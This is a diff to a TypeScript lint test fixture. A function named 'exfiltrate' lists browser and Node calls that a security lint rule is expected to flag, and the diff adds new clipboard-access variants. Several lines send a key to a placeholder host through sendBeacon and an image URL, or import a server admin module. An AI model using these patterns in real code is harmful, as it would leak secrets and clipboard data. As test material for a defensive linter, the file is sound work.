@@ -16,6 +16,9 @@ export function exfiltrate(el: HTMLElement) {
   open("https://example.invalid/"); // expect-lint-error
   navigator.sendBeacon("https://example.invalid/", key); // expect-lint-error
   void navigator.clipboard.readText(); // expect-lint-error
+  const clip = navigator.clipboard; // expect-lint-error
+  const { clipboard } = navigator; // expect-lint-error
+  void navigator.clipboard?.readText(); // expect-lint-error
   new Image().src = "https://example.invalid/" + key; // expect-lint-error
   new EventSource("https://example.invalid/"); // expect-lint-error
   void indexedDB.open("x"); // expect-lint-error
@@ -30,5 +33,5 @@ export function exfiltrate(el: HTMLElement) {
   void import(`@/core/supabase-server`); // expect-lint-error
   void import.meta.url; // expect-lint-error
   require("node:fs"); // expect-lint-error
-  return [getSupabaseAdmin, admin, win];
+  return [getSupabaseAdmin, admin, win, clip, clipboard];
 }
